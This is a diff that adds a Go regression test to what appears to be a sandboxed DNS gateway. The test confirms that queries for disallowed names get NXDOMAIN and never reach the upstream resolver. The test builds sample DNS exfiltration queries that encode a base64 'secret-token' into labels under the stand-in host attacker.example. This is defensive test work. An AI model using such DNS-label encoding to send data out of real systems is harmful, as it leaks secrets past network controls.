@@ -238,3 +238,33 @@ func readReply(t *testing.T, u *gonet.UDPConn) []byte {
 	}
 	return buf[:n]
 }
+
+// The exfiltration regression: a process at level tool that encodes data in the labels of queries for a name it
+// may not use gets NXDOMAIN for every one of them, over UDP and over TCP, and the upstream resolver, the only way
+// the data could leave, is never asked.
+func TestDNSExfiltrationRegression(t *testing.T) {
+	b := newBed(t, bedPolicy(Settings{Level: LevelTool, Names: mustRules(t, "api.example.test")}))
+	b.up.answers["api.example.test"] = netip.MustParseAddr(pubIP)
+	u := gatewayUDP(t, b)
+	defer u.Close()
+	for i := 0; i < 50; i++ {
+		leak := "c2VjcmV0LXRva2Vu" + strings.Repeat("a", i%7) + ".attacker.example"
+		u.Write(buildQuery(uint16(100+i), leak))
+		if resp := readReply(t, u); resp[3]&0xf != 3 {
+			t.Fatalf("query %d for %s: rcode %d, want NXDOMAIN", i, leak, resp[3]&0xf)
+		}
+	}
+	c, err := b.dial(gatewayS, 53)
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer c.Close()
+	writeFramed(c, buildQuery(200, "c2VjcmV0.attacker.example"))
+	c.SetReadDeadline(time.Now().Add(3 * time.Second))
+	if resp, err := readFramed(bufio.NewReader(c)); err != nil || resp[3]&0xf != 3 {
+		t.Fatalf("the TCP query: %v %v", resp, err)
+	}
+	if n := b.up.calls.Load() + b.up.tcpCalls.Load(); n != 0 {
+		t.Fatalf("the upstream resolver received %d queries for a name outside the tool set: the exfiltration channel is open", n)
+	}
+}
